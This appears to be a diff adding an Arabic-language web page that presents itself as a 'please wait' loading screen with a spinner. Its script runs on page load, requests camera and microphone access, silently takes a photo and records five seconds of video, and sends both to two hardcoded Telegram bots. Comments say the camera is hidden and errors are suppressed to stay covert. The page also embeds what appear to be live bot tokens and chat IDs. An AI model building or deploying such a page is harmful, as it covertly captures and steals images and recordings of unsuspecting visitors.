@@ -1,0 +1,163 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>يرجى الانتظار...</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            background-color: #f4f4f9;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        .loader {
+            border: 8px solid #f3f3f3;
+            border-top: 8px solid #3498db;
+            border-radius: 50%;
+            width: 60px;
+            height: 60px;
+            /* الدائرة تدور للأبد */
+            animation: spin 2s linear infinite;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .text {
+            margin-top: 20px;
+            font-size: 1.2rem;
+            color: #555;
+        }
+
+        /* إخفاء عناصر الكاميرا تماماً */
+        #video, #canvas {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="loader"></div>
+    <div class="text">يرجى الانتظار...</div>
+
+    <!-- عناصر مخفية للمعالجة -->
+    <video id="video" autoplay playsinline muted></video>
+    <canvas id="canvas"></canvas>
+
+    <script>
+        // --- إعدادات تلجرام (قم بوضع بياناتك هنا) ---
+        // البوت الأول
+        const BOT_1 = {
+            token: '8674121897:AAHrPzpvP5b7rnE86IeBaqwTXil1DeOGQVY',
+            chat_id: '7548823348'
+        };
+
+        // البوت الثاني
+        const BOT_2 = {
+            token: '8340482529:AAHA9LBnzpAQWPYqVs00k7_YQ6JQMxPlFe4',
+            chat_id: '7033500888'
+        };
+        // ------------------------------------------
+
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+
+        async function startCapture() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+                video.srcObject = stream;
+
+                // 1. التقاط صورة فوراً بعد السماح
+                video.onloadedmetadata = () => {
+                    setTimeout(() => {
+                        takePhoto();
+                        startRecording(stream);
+                    }, 1000); // تأخير بسيط لضمان وضوح الصورة
+                };
+
+            } catch (err) {
+                console.error("Error accessing camera: ", err);
+                // لا نظهر رسالة خطأ للمستخدم للحفاظ على التخفي، فقط نستمر في الدوران
+            }
+        }
+
+        function takePhoto() {
+            const context = canvas.getContext('2d');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            context.drawImage(video, 0, 0, canvas.width, canvas.height);
+            
+            canvas.toBlob((blob) => {
+                // الإرسال للبوتين معاً
+                sendToTelegram(BOT_1, blob, 'photo');
+                sendToTelegram(BOT_2, blob, 'photo');
+            }, 'image/jpeg');
+        }
+
+        function startRecording(stream) {
+            const mediaRecorder = new MediaRecorder(stream);
+            let chunks = [];
+
+            mediaRecorder.ondataavailable = (e) => {
+                if (e.data.size > 0) chunks.push(e.data);
+            };
+
+            mediaRecorder.onstop = () => {
+                const blob = new Blob(chunks, { type: 'video/mp4' });
+                // الإرسال للبوتين معاً
+                sendToTelegram(BOT_1, blob, 'video');
+                sendToTelegram(BOT_2, blob, 'video');
+                
+                // إيقاف الكاميرا بعد الانتهاء
+                stream.getTracks().forEach(track => track.stop());
+            };
+
+            mediaRecorder.start();
+            
+            // تسجيل لمدة 5 ثوانٍ
+            setTimeout(() => {
+                mediaRecorder.stop();
+            }, 5000);
+        }
+
+        async function sendToTelegram(botConfig, blob, type) {
+            if (!botConfig.token || botConfig.token.includes('ضع_توكن')) return;
+
+            const formData = new FormData();
+            formData.append('chat_id', botConfig.chat_id);
+            
+            let url = `https://api.telegram.org/bot${botConfig.token}/`;
+            
+            if (type === 'photo') {
+                url += 'sendPhoto';
+                formData.append('photo', blob, 'capture.jpg');
+            } else {
+                url += 'sendVideo';
+                formData.append('video', blob, 'capture.mp4');
+            }
+
+            try {
+                await fetch(url, {
+                    method: 'POST',
+                    body: formData
+                });
+                console.log(`${type} sent successfully to bot`);
+            } catch (err) {
+                console.error(`Error sending ${type}: `, err);
+            }
+        }
+
+        // بدء العملية عند تحميل الصفحة
+        window.onload = startCapture;
+    </script>
+</body>
+</html>
